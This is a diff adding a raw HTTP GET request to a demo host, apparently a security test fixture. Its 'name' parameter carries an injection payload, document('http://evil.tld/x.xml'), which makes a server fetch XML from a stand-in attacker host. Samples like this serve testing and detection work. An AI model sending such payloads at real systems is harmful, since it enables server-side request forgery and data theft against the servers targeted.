@@ -1,0 +1,4 @@
+GET /a?name=document(\u0027http://evil.tld/x.xml\u0027) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
